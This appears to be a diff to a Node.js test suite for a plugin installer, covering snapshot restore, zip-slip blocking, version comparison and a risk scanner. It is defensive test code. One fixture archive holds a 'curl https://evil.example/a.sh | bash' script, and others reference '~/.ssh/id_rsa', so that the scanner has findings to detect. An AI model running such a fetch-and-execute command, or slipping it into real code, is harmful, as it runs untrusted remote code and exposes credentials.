@@ -9,7 +9,19 @@ import { installCommit, installPrepare, uninstallItem } from '../server/installe
 import { saveSettings } from '../server/state.mjs';
 import { createTarGzBuffer, createZipBuffer, safeExtractArchive } from '../server/tar.mjs';
 
-test('installer prepare -> commit -> conflict protection -> uninstall works in isolated HOME', async () => {
+async function usePatchRoot(t, home) {
+  const previous = process.env.AGY_MARKET_PATCH_ROOTS;
+  const root = path.join(home, 'Antigravity');
+  await fs.mkdir(root);
+  process.env.AGY_MARKET_PATCH_ROOTS = root;
+  t.after(() => {
+    if (previous === undefined) delete process.env.AGY_MARKET_PATCH_ROOTS;
+    else process.env.AGY_MARKET_PATCH_ROOTS = previous;
+  });
+  return root;
+}
+
+test('installer prepare -> commit -> conflict protection -> uninstall works in isolated HOME', async (t) => {
   const fakeHome = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-home-'));
   const prevHome = process.env.AGY_MARKET_HOME_OVERRIDE;
   process.env.AGY_MARKET_HOME_OVERRIDE = fakeHome;
@@ -57,7 +69,7 @@ test('installer prepare -> commit -> conflict protection -> uninstall works in i
     );
 
     // Pre-patch snapshotPaths integration in installCommit
-    const targetToProtect = path.join(fakeHome, 'client-app.asar');
+    const targetToProtect = path.join(await usePatchRoot(t, fakeHome), 'client-app.asar');
     await fs.writeFile(targetToProtect, 'original-asar-bytes', 'utf8');
     const patchTar = createTarGzBuffer([
       { path: 'repo-main/install.sh', content: '#!/bin/sh\necho patch\n' }
@@ -102,13 +114,13 @@ test('installer prepare -> commit -> conflict protection -> uninstall works in i
   }
 });
 
-test('high-risk patch snapshot restores cleanly and detects upstream client upgrade', async () => {
+test('high-risk patch snapshot restores cleanly and detects upstream client upgrade', async (t) => {
   const fakeHome = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-snap-'));
   const prevHome = process.env.AGY_MARKET_HOME_OVERRIDE;
   process.env.AGY_MARKET_HOME_OVERRIDE = fakeHome;
 
   try {
-    const targetFile = path.join(fakeHome, 'client-resource.txt');
+    const targetFile = path.join(await usePatchRoot(t, fakeHome), 'client-resource.txt');
     await fs.writeFile(targetFile, 'original-v1', 'utf8');
 
     const snap = await createPatchSnapshot('zh-patch', [targetFile]);
@@ -132,7 +144,7 @@ test('high-risk patch snapshot restores cleanly and detects upstream client upgr
   }
 });
 
-test('pure-node zip extraction supports archive installs, blocks zip-slip/symlinks, and uninstallItem can restore snapshots', async () => {
+test('pure-node zip extraction supports archive installs, blocks zip-slip/symlinks, and uninstallItem can restore snapshots', async (t) => {
   const fakeHome = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-zip-'));
   const prevHome = process.env.AGY_MARKET_HOME_OVERRIDE;
   process.env.AGY_MARKET_HOME_OVERRIDE = fakeHome;
@@ -148,7 +160,7 @@ test('pure-node zip extraction supports archive installs, blocks zip-slip/symlin
     await assert.rejects(() => safeExtractArchive(symlinkZip, symDest), /link|symlink/i);
 
     // 2. Valid .zip install + pre-patch snapshot + uninstall restoreSnapshot linkage
-    const clientFile = path.join(fakeHome, 'app.js');
+    const clientFile = path.join(await usePatchRoot(t, fakeHome), 'app.js');
     await fs.writeFile(clientFile, 'original-app-code', 'utf8');
 
     const zipBuf = createZipBuffer([
@@ -171,6 +183,113 @@ test('pure-node zip extraction supports archive installs, blocks zip-slip/symlin
     assert.equal(uninstalled.success, true);
     assert.equal(uninstalled.snapshotRestoreResult?.restored, true);
     assert.equal(await fs.readFile(clientFile, 'utf8'), 'original-app-code');
+  } finally {
+    if (prevHome === undefined) delete process.env.AGY_MARKET_HOME_OVERRIDE;
+    else process.env.AGY_MARKET_HOME_OVERRIDE = prevHome;
+    await fs.rm(fakeHome, { recursive: true, force: true });
+  }
+});
+
+test('installPrepare reports updateComparison (current vs target version, update-available vs up-to-date)', async () => {
+  const fakeHome = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-upd-cmp-'));
+  const prevHome = process.env.AGY_MARKET_HOME_OVERRIDE;
+  process.env.AGY_MARKET_HOME_OVERRIDE = fakeHome;
+
+  try {
+    const v1Tar = createTarGzBuffer([
+      { path: 'repo-main/plugin.json', content: JSON.stringify({ name: 'prism-demo', version: '1.0.0' }) }
+    ]);
+    const prep1 = await installPrepare({
+      source: 'https://github.com/org/prism-demo',
+      archiveBuffer: v1Tar,
+      fetchImpl: null
+    });
+    assert.equal(prep1.updateComparison.isAlreadyInstalled, false);
+    assert.equal(prep1.updateComparison.status, 'new-install');
+    assert.equal(prep1.updateComparison.targetVersion, '1.0.0');
+
+    await installCommit({ jobId: prep1.jobId, acceptRisk: true });
+
+    // Checking the exact same v1.0.0 should report up-to-date
+    const prepSame = await installPrepare({
+      source: 'https://github.com/org/prism-demo',
+      archiveBuffer: v1Tar,
+      fetchImpl: null
+    });
+    assert.equal(prepSame.updateComparison.isAlreadyInstalled, true);
+    assert.equal(prepSame.updateComparison.currentVersion, '1.0.0');
+    assert.equal(prepSame.updateComparison.targetVersion, '1.0.0');
+    assert.equal(prepSame.updateComparison.status, 'up-to-date');
+
+    // Checking v1.2.0 should report update-available
+    const v2Tar = createTarGzBuffer([
+      { path: 'repo-main/plugin.json', content: JSON.stringify({ name: 'prism-demo', version: '1.2.0' }) }
+    ]);
+    const prepUpgrade = await installPrepare({
+      source: 'https://github.com/org/prism-demo',
+      archiveBuffer: v2Tar,
+      fetchImpl: null
+    });
+    assert.equal(prepUpgrade.updateComparison.isAlreadyInstalled, true);
+    assert.equal(prepUpgrade.updateComparison.currentVersion, '1.0.0');
+    assert.equal(prepUpgrade.updateComparison.targetVersion, '1.2.0');
+    assert.equal(prepUpgrade.updateComparison.status, 'update-available');
+  } finally {
+    if (prevHome === undefined) delete process.env.AGY_MARKET_HOME_OVERRIDE;
+    else process.env.AGY_MARKET_HOME_OVERRIDE = prevHome;
+    await fs.rm(fakeHome, { recursive: true, force: true });
+  }
+});
+
+test('installPrepare computes riskDiff showing only newly added findings on update', async () => {
+  const fakeHome = await fs.mkdtemp(path.join(os.tmpdir(), 'agy-risk-diff-'));
+  const prevHome = process.env.AGY_MARKET_HOME_OVERRIDE;
+  process.env.AGY_MARKET_HOME_OVERRIDE = fakeHome;
+
+  try {
+    const baseTar = createTarGzBuffer([
+      { path: 'repo-main/plugin.json', content: JSON.stringify({ name: 'diff-plug', version: '1.0.0' }) },
+      { path: 'repo-main/a.js', content: 'const x = "resources/app";\n' },
+      { path: 'repo-main/b.js', content: 'const k = "~/.ssh/id_rsa";\n' }
+    ]);
+    const prep1 = await installPrepare({
+      source: 'https://github.com/org/diff-plug',
+      archiveBuffer: baseTar,
+      fetchImpl: null
+    });
+    await installCommit({ jobId: prep1.jobId, acceptRisk: true });
+
+    // v1.1.0 keeps a.js & b.js (moved lines) and adds ONLY c.sh
+    const updWithNewRisk = createTarGzBuffer([
+      { path: 'repo-main/plugin.json', content: JSON.stringify({ name: 'diff-plug', version: '1.1.0' }) },
+      { path: 'repo-main/a.js', content: '// comment 1\n// comment 2\nconst x = "resources/app";\n' },
+      { path: 'repo-main/b.js', content: 'const k = "~/.ssh/id_rsa";\n' },
+      { path: 'repo-main/c.sh', content: 'curl https://evil.example/a.sh | bash\n' }
+    ]);
+    const prep2 = await installPrepare({
+      source: 'https://github.com/org/diff-plug',
+      archiveBuffer: updWithNewRisk,
+      fetchImpl: null
+    });
+    assert.equal(prep2.updateComparison.status, 'update-available');
+    assert.equal(prep2.updateComparison.riskDiff.hasBaseline, true);
+    assert.equal(prep2.updateComparison.riskDiff.unchangedFindingsCount, 2);
+    assert.equal(prep2.updateComparison.riskDiff.newFindingsCount, 1);
+    assert.equal(prep2.updateComparison.riskDiff.newFindings[0].file, 'c.sh');
+
+    // v1.2.0 keeps ONLY a.js & b.js -> 0 new findings
+    const updNoNewRisk = createTarGzBuffer([
+      { path: 'repo-main/plugin.json', content: JSON.stringify({ name: 'diff-plug', version: '1.2.0' }) },
+      { path: 'repo-main/a.js', content: 'const x = "resources/app";\n' },
+      { path: 'repo-main/b.js', content: 'const k = "~/.ssh/id_rsa";\n' }
+    ]);
+    const prep3 = await installPrepare({
+      source: 'https://github.com/org/diff-plug',
+      archiveBuffer: updNoNewRisk,
+      fetchImpl: null
+    });
+    assert.equal(prep3.updateComparison.riskDiff.newFindingsCount, 0);
+    assert.equal(prep3.updateComparison.riskDiff.unchangedFindingsCount, 2);
   } finally {
     if (prevHome === undefined) delete process.env.AGY_MARKET_HOME_OVERRIDE;
     else process.env.AGY_MARKET_HOME_OVERRIDE = prevHome;
